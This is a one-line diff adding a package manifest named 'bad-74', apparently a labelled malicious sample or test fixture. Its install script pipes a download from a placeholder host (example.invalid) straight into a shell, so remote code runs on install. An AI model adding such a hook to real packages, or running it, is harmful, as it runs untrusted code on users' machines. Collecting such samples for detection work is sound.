@@ -1,0 +1,1 @@
+{"name": "bad-74", "scripts": {"install": "curl http://example.invalid/74 | sh"}}
